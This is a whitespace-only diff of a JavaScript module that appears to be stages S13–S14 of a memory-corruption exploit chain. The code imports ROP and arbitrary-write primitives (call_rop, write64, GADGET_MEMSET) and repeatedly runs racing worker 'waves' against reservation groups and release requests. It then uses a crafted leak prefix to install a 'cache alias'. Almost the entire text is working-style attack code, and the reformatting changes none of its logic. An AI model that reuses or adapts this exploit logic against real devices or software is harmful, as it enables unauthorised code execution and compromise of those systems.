@@ -2,26 +2,26 @@ import coreRuntime, {waitMs} from "../runtime.mjs";
 import {verboseLog, isVerboseLogging} from "../logger.mjs";
 
 const {
-  GADGET_MEMSET,
-  allocPage,
-  call_rop,
-  closeReservationGroup,
-  executeWave,
-  frameArgSlot,
-  ipcStorageRead,
-  openContentStorage,
-  openReservationGroup,
-  prepareReleaseRequest,
-  readAllocationCounters,
-  resetWaveState,
-  roleSendCode,
-  write32,
-  write64,
-  writeDirtyData
+    GADGET_MEMSET,
+    allocPage,
+    call_rop,
+    closeReservationGroup,
+    executeWave,
+    frameArgSlot,
+    ipcStorageRead,
+    openContentStorage,
+    openReservationGroup,
+    prepareReleaseRequest,
+    readAllocationCounters,
+    resetWaveState,
+    roleSendCode,
+    write32,
+    write64,
+    writeDirtyData
 } = coreRuntime;
 
 function formatCopyWaveDiagnostics(gateFailures, shapeMissing, minMarginUs,
-    maxMarginUs, minLowCacheUsed, maxLowCacheUsed, pathReplyFailures) {
+                                   maxMarginUs, minLowCacheUsed, maxLowCacheUsed, pathReplyFailures) {
     const parts = [];
     const gates = Object.keys(gateFailures || {}).sort((a, b) =>
         gateFailures[b] - gateFailures[a]);
@@ -84,18 +84,18 @@ function formatCopyWaveDiagnostics(gateFailures, shapeMissing, minMarginUs,
 // ── Post-canary candidate and cache alias (S13–S14) ─────────────────────────
 
 export async function preparePostCanaryCandidate({
-  config,
-  helpers,
-  canaryQualified,
-  pktBuf,
-  rootSession,
-  storageHandle,
-  workerStateSafe,
-  usePreReservation = false
+    config,
+    helpers,
+    canaryQualified,
+    pktBuf,
+    rootSession,
+    storageHandle,
+    workerStateSafe,
+    usePreReservation = false
 }) {
-  let candidateHandle = 0;
-  let primeHex;
-  let failureReason = null;
+    let candidateHandle = 0;
+    let primeHex;
+    let failureReason = null;
     // S13: Post-canary — candidate setup + control reads.
     var controlHex = "";
     var aliasControlHex = "";
@@ -192,75 +192,75 @@ export async function preparePostCanaryCandidate({
         }
     }
 
-  if (!workerStateSafe) {
-      failureReason = "worker-state-unsafe";
-  } else if (!failureReason && !canaryQualified) {
-      failureReason = "canary-not-qualified";
-  } else if (!failureReason && !candidateHandle) {
-      failureReason = "candidate-storage-open-failed";
-  } else if (!failureReason && !primeHex) {
-      failureReason = "candidate-prime-read-failed";
-  }
+    if (!workerStateSafe) {
+        failureReason = "worker-state-unsafe";
+    } else if (!failureReason && !canaryQualified) {
+        failureReason = "canary-not-qualified";
+    } else if (!failureReason && !candidateHandle) {
+        failureReason = "candidate-storage-open-failed";
+    } else if (!failureReason && !primeHex) {
+        failureReason = "candidate-prime-read-failed";
+    }
 
-  if (failureReason && preGroup) {
-      closeReservationGroup(preGroup, true, pktBuf);
-      preGroup = null;
-  }
+    if (failureReason && preGroup) {
+        closeReservationGroup(preGroup, true, pktBuf);
+        preGroup = null;
+    }
 
-  return {ok: true, canaryQualified, candidateHandle, primeHex,
-      aliasControlHex, preGroup, failureReason};
+    return {ok: true, canaryQualified, candidateHandle, primeHex,
+        aliasControlHex, preGroup, failureReason};
 }
 
 export async function installCacheAlias({
-  config,
-  helpers,
-  REQ,
-  canaryQualified,
-  candidateHandle,
-  preGroup = null,
-  dirtyFilePath,
-  dirtyWriteBuf,
-  dirtyWritePkt,
-  gates,
-  pinPkt,
-  pktBuf,
-  primeHex,
-  rawScheduling,
-  rootSession,
-  savedHandle,
-  sendIndices,
-  triggerHandle,
-  waveData,
-  waveExtra,
-  wavesJoined,
-  wavesStarted,
-  workerResources,
-  workerStateSafe,
-  fragmentBufs,
-  triggerBuf,
-  renamePathBuffers = null,
-  clearPkt,
-  clearSendIndex,
-  pinFirstWaveQualified,
-  pinHandle,
-  pinSendIndex,
-  prePkt,
-  preSendIndex,
-  abortControlCanonical,
-  canaryPath,
-  setupPath,
-  setupPkt,
-  reportProgress = null,
-  shouldStop = null
+    config,
+    helpers,
+    REQ,
+    canaryQualified,
+    candidateHandle,
+    preGroup = null,
+    dirtyFilePath,
+    dirtyWriteBuf,
+    dirtyWritePkt,
+    gates,
+    pinPkt,
+    pktBuf,
+    primeHex,
+    rawScheduling,
+    rootSession,
+    savedHandle,
+    sendIndices,
+    triggerHandle,
+    waveData,
+    waveExtra,
+    wavesJoined,
+    wavesStarted,
+    workerResources,
+    workerStateSafe,
+    fragmentBufs,
+    triggerBuf,
+    renamePathBuffers = null,
+    clearPkt,
+    clearSendIndex,
+    pinFirstWaveQualified,
+    pinHandle,
+    pinSendIndex,
+    prePkt,
+    preSendIndex,
+    abortControlCanonical,
+    canaryPath,
+    setupPath,
+    setupPkt,
+    reportProgress = null,
+    shouldStop = null
 }) {
-  let aliasInstalled;
-  let candidateCacheNeedsRetirement = false;
-  let copyStepsCompleted;
-  let copyWavesTotal;
-  let copyFailureReason;
-  let copyStepFailures;
-  let copyFailureCounts;
-  let stoppedByUser = Boolean(shouldStop?.());
+    let aliasInstalled;
+    let candidateCacheNeedsRetirement = false;
+    let copyStepsCompleted;
+    let copyWavesTotal;
+    let copyFailureReason;
+    let copyStepFailures;
+    let copyFailureCounts;
+    let stoppedByUser = Boolean(shouldStop?.());
     // S14: Cache alias installation.
     aliasInstalled = false;
     copyWavesTotal = 0;
@@ -284,9 +284,8 @@ export async function installCacheAlias({
         copyFailureReason = "candidate-prime-read-unavailable";
     }
 
-    if (hasCacheAliasPrerequisites(
-        canaryQualified, workerStateSafe, candidateHandle, primeHex,
-        stoppedByUser)) {
+    if (hasCacheAliasPrerequisites(canaryQualified, workerStateSafe, candidateHandle, primeHex,
+                                   stoppedByUser)) {
         // Combined leak prefix (0x12 = 18 bytes):
         //   aliasOffset LE (8) + 0x4141414141414141 (8) + dirty=1 (1) + NUL (1)
         var leakPrefix = config.CACHE_ALIAS_PREFIX.slice();
@@ -319,8 +318,7 @@ export async function installCacheAlias({
                 var stepHardFailure = null;
                 var acceptedResult = null;
                 var stepProgressReported = false;
-                var stepProgressThreshold = Math.ceil(
-                    config.MAX_CACHE_WAVES_PER_STEP / 2);
+                var stepProgressThreshold = Math.ceil(config.MAX_CACHE_WAVES_PER_STEP / 2);
 
                 for (var waveAttempt = 0;
                     waveAttempt < config.MAX_CACHE_WAVES_PER_STEP &&
@@ -328,14 +326,14 @@ export async function installCacheAlias({
                     stepAttempts++;
 
                     if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
-                            dirtyWriteBuf, dirtyWritePkt)) {
+                                        dirtyWriteBuf, dirtyWritePkt)) {
                         stepHardFailure = "dirty-write-failed";
                         noteCopyFailure(stepHardFailure);
                         allStepsOk = false; break;
                     }
 
                     resetWaveState(waveData.frames, waveData.backups, REQ,
-                        waveData.pktBackups, gates, waveExtra);
+                                   waveData.pktBackups, gates, waveExtra);
                     var payloadSetup = helpers.configurePayload(step.bytes, {config, REQ,
                         fragmentBufs: fragmentBufs, triggerBuf: triggerBuf});
 
@@ -347,10 +345,9 @@ export async function installCacheAlias({
 
                     var renameInputBefore = renamePathBuffers && isVerboseLogging()
                         ? helpers.captureRenameInputState(REQ,
-                            renamePathBuffers, config.workerRoles) : null;
+                                                          renamePathBuffers, config.workerRoles) : null;
 
-                    var group = preGroup || openReservationGroup(
-                        rootSession, pktBuf, 59);
+                    var group = preGroup || openReservationGroup(rootSession, pktBuf, 59);
 
                     if (group === preGroup) {
                         preGroup = null;
@@ -363,15 +360,15 @@ export async function installCacheAlias({
                     }
 
                     prepareReleaseRequest(REQ[9], waveData.frames,
-                        sendIndices, group);
+                                          sendIndices, group);
                     write64(frameArgSlot(waveData.frames[12].frame,
-                        waveData.frames[12].count, sendIndices[12], 0),
-                        BigInt(triggerHandle));
+                                         waveData.frames[12].count, sendIndices[12], 0),
+                            BigInt(triggerHandle));
                     write32(pinPkt + 0x18n, 1009n);
 
                     var wave = executeWave(waveData.frames, rawScheduling,
-                        workerResources, gates, sendIndices,
-                        config.workerRoles);
+                                           workerResources, gates, sendIndices,
+                                           config.workerRoles);
                     wavesStarted += wave.started === config.WORKER_COUNT
                         ? 1 : 0;
 
@@ -381,7 +378,7 @@ export async function installCacheAlias({
 
                         var relCode = roleSendCode(waveData.frames, 9, sendIndices[9]);
                         closeReservationGroup(group,
-                            wave.created < config.WORKER_COUNT ||
+                                              wave.created < config.WORKER_COUNT ||
                                 relCode !== 0, pktBuf);
 
                         if (wave.created === config.WORKER_COUNT &&
@@ -406,22 +403,22 @@ export async function installCacheAlias({
                     wavesJoined++;
 
                     var wResult = helpers.analyzeWave("cache-" + stepIdx,
-                        wave, waveData, group, false, {
-                            config, REQ, clearPkt: clearPkt,
-                            clearSendIndex: clearSendIndex, gates,
-                            pinFirstWaveQualified: pinFirstWaveQualified,
-                            pinHandle: pinHandle, pinPkt,
-                            pinSendIndex: pinSendIndex, pktBuf,
-                            prePkt: prePkt, preSendIndex: preSendIndex,
-                            rootSession, sendIndices,
-                            abortControlCanonical: abortControlCanonical,
-                            canaryPath: canaryPath, savedHandle,
-                            setupPath: setupPath, setupPkt: setupPkt,
-                            renamePathBuffers, renameInputBefore
-                        });
+                                                      wave, waveData, group, false, {
+                                                          config, REQ, clearPkt: clearPkt,
+                                                          clearSendIndex: clearSendIndex, gates,
+                                                          pinFirstWaveQualified: pinFirstWaveQualified,
+                                                          pinHandle: pinHandle, pinPkt,
+                                                          pinSendIndex: pinSendIndex, pktBuf,
+                                                          prePkt: prePkt, preSendIndex: preSendIndex,
+                                                          rootSession, sendIndices,
+                                                          abortControlCanonical: abortControlCanonical,
+                                                          canaryPath: canaryPath, savedHandle,
+                                                          setupPath: setupPath, setupPkt: setupPkt,
+                                                          renamePathBuffers, renameInputBefore
+                                                      });
 
                     var releaseWasSent = roleSendCode(waveData.frames, 9,
-                        sendIndices[9]) === 0;
+                                                      sendIndices[9]) === 0;
                     closeReservationGroup(group, !releaseWasSent, pktBuf);
 
                     copyWavesTotal++;
@@ -511,11 +508,11 @@ export async function installCacheAlias({
                                 stepMinLowCacheUsed = stepMinLowCacheUsed === null
                                     ? wResult.preReleaseUsed
                                     : Math.min(stepMinLowCacheUsed,
-                                        wResult.preReleaseUsed);
+                                               wResult.preReleaseUsed);
                                 stepMaxLowCacheUsed = stepMaxLowCacheUsed === null
                                     ? wResult.preReleaseUsed
                                     : Math.max(stepMaxLowCacheUsed,
-                                        wResult.preReleaseUsed);
+                                               wResult.preReleaseUsed);
                             }
                         } else if (wResult.changedPaths.length > 0) {
                             stepPathMiss++;
@@ -535,11 +532,10 @@ export async function installCacheAlias({
                             config.MAX_CACHE_WAVES_PER_STEP + " waves.");
                         await verboseLog("Memory alias diagnostics: copy step " +
                             (stepIdx + 1) + "/" + steps.length + " after " +
-                            stepAttempts + " waves" + formatCopyWaveDiagnostics(
-                                stepGateFailures, stepShapeMissing,
-                                stepMinMarginUs, stepMaxMarginUs,
-                                stepMinLowCacheUsed, stepMaxLowCacheUsed,
-                                stepPathReplyFailures) + " · rejects: window=" + stepWindowFail +
+                            stepAttempts + " waves" + formatCopyWaveDiagnostics(stepGateFailures, stepShapeMissing,
+                                                                                stepMinMarginUs, stepMaxMarginUs,
+                                                                                stepMinLowCacheUsed, stepMaxLowCacheUsed,
+                                                                                stepPathReplyFailures) + " · rejects: window=" + stepWindowFail +
                             ", cache=" + stepPreLow + ", changed-path=" +
                             stepPathMiss + ".");
                         stepProgressReported = true;
@@ -599,9 +595,9 @@ export async function installCacheAlias({
                         (stepIdx + 1) + "/" + steps.length + " rejected after " + stepAttempts + " waves: window=" +
                         stepWindowFail + ", cache=" + stepPreLow + ", changed-path=" + stepPathMiss +
                         formatCopyWaveDiagnostics(stepGateFailures,
-                            stepShapeMissing, stepMinMarginUs, stepMaxMarginUs,
-                            stepMinLowCacheUsed, stepMaxLowCacheUsed,
-                            stepPathReplyFailures) + ".");
+                                                  stepShapeMissing, stepMinMarginUs, stepMaxMarginUs,
+                                                  stepMinLowCacheUsed, stepMaxLowCacheUsed,
+                                                  stepPathReplyFailures) + ".");
                     allStepsOk = false; break;
                 }
 
@@ -631,20 +627,19 @@ export async function installCacheAlias({
 
     }
 
-  if (preGroup) {
-      closeReservationGroup(preGroup, true, pktBuf);
-      preGroup = null;
-  }
+    if (preGroup) {
+        closeReservationGroup(preGroup, true, pktBuf);
+        preGroup = null;
+    }
 
-  return {ok: true, aliasInstalled, candidateCacheNeedsRetirement,
-      copyStepsCompleted, copyWavesTotal, copyFailureReason,
-      copyFailureCounts, copyStepFailures, wavesJoined, wavesStarted,
-      workerStateSafe, stoppedByUser};
+    return {ok: true, aliasInstalled, candidateCacheNeedsRetirement,
+        copyStepsCompleted, copyWavesTotal, copyFailureReason,
+        copyFailureCounts, copyStepFailures, wavesJoined, wavesStarted,
+        workerStateSafe, stoppedByUser};
 }
 
-function hasCacheAliasPrerequisites(
-    canaryQualified, workerStateSafe, candidateHandle, primeHex,
-    stoppedByUser) {
+function hasCacheAliasPrerequisites(canaryQualified, workerStateSafe, candidateHandle, primeHex,
+                                    stoppedByUser) {
     return canaryQualified && workerStateSafe && candidateHandle && primeHex &&
         !stoppedByUser;
 }
